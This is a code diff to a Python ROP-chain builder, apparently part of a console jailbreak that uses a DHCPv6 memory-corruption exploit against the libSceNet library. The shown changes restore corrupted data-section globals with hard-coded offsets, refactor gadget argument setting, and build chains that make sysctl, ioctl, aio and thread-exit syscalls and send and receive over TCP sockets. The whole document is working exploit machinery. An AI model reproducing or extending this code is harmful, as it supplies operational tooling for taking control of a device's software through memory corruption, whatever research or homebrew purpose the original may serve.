@@ -272,17 +272,23 @@ class Rop:
         """Full repair of libSceNet data section after DHCPv6 exploit.
 
         Fixes all corruption from the exploit's exchanges:
-          - timer_mgr_head (N+0x65230): zeroed (dangling timer chain)
-          - data_start (N+0x49160): restored to N+0x49170
-          - session_list_head (N+0x65218,0x65220): zeroed (dangling fake session)
-          - BSS unlink artifacts (N+0x50008,0x50010): zeroed (FreeChunk
-            unlink writes fd/bk to these benign BSS addresses)"""
+          - timer_mgr_head (N+0x65230): zeroed (stops dangling timer walk)
+          - timer free_head/tail: zeroed
+          - session_list_head (N+0x65218,0x65220): zeroed
+          - BSS unlink artifacts (N+0x50008,0x50010): zeroed
+          - DHCPv6 globals (fds, thread, state): zeroed
+          - data_start (N+0x49160): restored to N+buf_recv
+          - sceNetSync(3): mutex unlocked, condvar signaled
+
+        DHCPv6 fd values are zeroed but not close()'d — this is called by
+        every phase0() so close must not be here (second call would close
+        fd 0). The 3 leaked fds are harmless."""
         N = self.N
         LOAD = self.LC + LC_LOAD_RDI
         tmr = N_OFF_TMR6
         sh = N_SESSION_HEAD
 
-        # Zero: timer_mgr, session_list, BSS artifacts, ALL DHCPv6 globals
+        # Zero timer_mgr and session_list first to stop dangling walks
         self.pop_rax(0)
         self.pop_rdi(N + N_OFF_TMR6_HEAD);  self.store()
         self.pop_rdi(N + tmr + 0x10);       self.store()  # timer free_head
@@ -340,22 +346,20 @@ class Rop:
         R8=newlen must be 4 (sizeof(int)). Set via JOP."""
         self.align()
         self.set_r8(4)
-        self.pop_rdi(name_addr); self.pop_rsi(0)
-        self.pop_rdx(0); self.pop_rcx(val_addr)
+        self.set_args(name_addr, 0, 0, val_addr)
         self.call_lk('sysctlbyname')
 
     def sysctl_read(self, mib_addr, miblen, out_addr, lenp_addr):
         """__sysctl(mib, len, out, &outlen, NULL, 0).
         R8/R9 are stale but ignored since newp(RCX)=0."""
         self.align()
-        self.pop_rdi(mib_addr); self.pop_rsi(miblen)
-        self.pop_rdx(out_addr); self.pop_rcx(lenp_addr)
+        self.set_args(mib_addr, miblen, out_addr, lenp_addr)
         self.call_lk('__sysctl')
 
     def ioctl_n(self, fd, request, arg):
         """ioctl(fd, request, arg) via libSceNet PLT — 3 args."""
         self.align()
-        self.pop_rdi(fd); self.pop_rsi(request); self.pop_rdx(arg)
+        self.set_args(fd, request, arg)
         self.call_n(N_PLT_IOCTL)
 
     def aio_multi_wait_mode0(self, ids_addr, nids, states_addr, timeout_addr):
@@ -367,10 +371,7 @@ class Rop:
 
         SYS_AIO_MULTI_WAIT = 0x297
         self.pop_rax(SYS_AIO_MULTI_WAIT)
-        self.pop_rdi(ids_addr)
-        self.pop_rsi(nids)
-        self.pop_rdx(states_addr)
-        self.pop_rcx(0)             # mode = 0 → R10
+        self.set_args(ids_addr, nids, states_addr, 0)
         self.qw(self.LK_base + LK['clean_syscall'])
 
     def halt(self):
@@ -394,54 +395,14 @@ class Rop:
         return dummy_off, frame_off
 
     def exit_thread(self):
-        """Cleanly terminate the current thread via thr_exit(NULL).
-        WARNING: crashes if the thread holds a lock — use exit_thread_clean()
-        for the DHCPv6 timer thread which holds sceNetSync(3)."""
+        """Terminate the current thread via thr_exit(NULL).
+        Call repair_net_state() first to release sceNetSync(3)."""
         SYS_THR_EXIT = 431
         if (self.pos() // 8) % 2 == 0:
             self.nop()
         self.pop_rax(SYS_THR_EXIT)
         self.pop_rdi(0)
         self.qw(self.LK_base + LK['clean_syscall'])
-        self._has_ending = True
-
-    def exit_thread_clean(self):
-        """Full DHCPv6 teardown + thread exit, enabling re-exploitation.
-
-        Replicates sceNetAddrConfig6Stop's cleanup path:
-          1. Close DHCPv6 socket (N+0x65248), RA socket (N+0x6524c), epoll (N+0x65250)
-          2. Zero all DHCPv6 globals (0x65248-0x65268)
-          3. SignalDhcp6EventLoop() — releases sceNetSync(3)
-          4. sceNetThreadExit() — calls scePthreadExit(0)
-
-        After this, sceNetAddrConfig6Start can reinitialize from scratch.
-        NOTE: currently causes crash on "Test Internet Connection" — use halt=True instead."""
-        LOAD = self.LC + LC_LOAD_RDI       # mov rax,[rdi]; ret
-        sh = N_SESSION_HEAD
-
-        # Close 3 fds: load fd from global, store into close's RDI, call close
-        for fd_delta in [0x30, 0x34, 0x38]:
-            self.pop_rdi(self.N + sh + fd_delta)
-            self.qw(LOAD)                   # RAX = fd value
-            fd_slot = self.pos() + 8
-            self.pop_rdi(0)
-            self.store()                    # [fd_slot] = fd
-            self.align()
-            self.set(fd_slot, self.addr(self.pos() + 8))
-            self.pop_rdi(0)                 # patched with fd
-            self.call_lk('close')
-
-        # Zero DHCPv6 globals (5 qwords from session_head+0x30)
-        self.pop_rax(0)
-        for delta in [0x30, 0x38, 0x40, 0x48, 0x50]:
-            self.pop_rdi(self.N + sh + delta)
-            self.store()
-
-        # Release sync lock + exit thread
-        self.align()
-        self.call_n(_sn['signal_eventloop'])
-        self.align()
-        self.call_n(_sn['thread_exit'])
         self._has_ending = True
 
     def tcp_send(self, length):
@@ -451,16 +412,19 @@ class Rop:
         conn_fd_loc = self.conn_fd_loc
         self.align()
         _mcpy_dst = self.pos() + 8
-        self.pop_rdi(0)
-        self.pop_rsi(conn_fd_loc)
-        self.pop_rdx(8)
+        self.set_args(0, conn_fd_loc, 8)
         self.call_n(N_PLT_MEMCPY)
 
         _tcp_fd = self.target()
         self.pop_rdi(0)
-        buf_slot = self.pos() + 8
-        self.pop_rsi(0)               # → data buffer (caller patches)
-        self.pop_rdx(length)
+        if LC_POP_RDX is None:
+            self.pop_rdx(length)
+            buf_slot = self.pos() + 8
+            self.pop_rsi(0)           # → data buffer (caller patches)
+        else:
+            buf_slot = self.pos() + 8
+            self.pop_rsi(0)           # → data buffer (caller patches)
+            self.pop_rdx(length)
         self.call_lk('write')
 
         self.set(_mcpy_dst, self.addr(_tcp_fd))
@@ -483,9 +447,7 @@ class Rop:
         # memcpy conn_fd → read's fd slot
         self.align()
         mcpy_dst = self.pos() + 8
-        self.pop_rdi(0)
-        self.pop_rsi(conn_fd_loc)
-        self.pop_rdx(8)
+        self.set_args(0, conn_fd_loc, 8)
         self.call_n(N_PLT_MEMCPY)
 
         # recvfrom(conn_fd, dest, size, MSG_WAITALL, NULL, NULL)
@@ -500,9 +462,14 @@ class Rop:
         self.pop_rax(SYS_RECVFROM)
         rd_fd = self.target()
         self.pop_rdi(0)                           # fd (patched by memcpy)
-        rsi_recv = self.pos() + 8
-        self.pop_rsi(0)                           # buf = dest (patched)
-        self.pop_rdx(size)                        # len
+        if LC_POP_RDX is None:
+            self.pop_rdx(size)                    # len
+            rsi_recv = self.pos() + 8
+            self.pop_rsi(0)                       # buf = dest (patched)
+        else:
+            rsi_recv = self.pos() + 8
+            self.pop_rsi(0)                       # buf = dest (patched)
+            self.pop_rdx(size)                    # len
         self.pop_rcx(MSG_WAITALL)                 # flags → R10
         self.qw(self.LK_base + LK['clean_syscall'])
 
@@ -531,9 +498,14 @@ class Rop:
             self.align()
             dest_slots.append(self.pos() + 8)
             self.pop_rdi(0)
-            source_slots.append(self.pos() + 8)
-            self.pop_rsi(0)
-            self.pop_rdx(8)
+            if LC_POP_RDX is None:
+                self.pop_rdx(8)
+                source_slots.append(self.pos() + 8)
+                self.pop_rsi(0)
+            else:
+                source_slots.append(self.pos() + 8)
+                self.pop_rsi(0)
+                self.pop_rdx(8)
             self.call_n(N_PLT_MEMCPY)
 
         recv_slot, pivot_slot = self.reload_loop(
@@ -593,7 +565,7 @@ class Rop:
 
     def build(self, auto_ending=True):
         if auto_ending and not self._has_ending:
-            self.exit_thread_clean()
+            self.exit_thread()
         for s, t in self._links:
             struct.pack_into('<Q', self.buf, s, self.addr(t))
         self.validate()
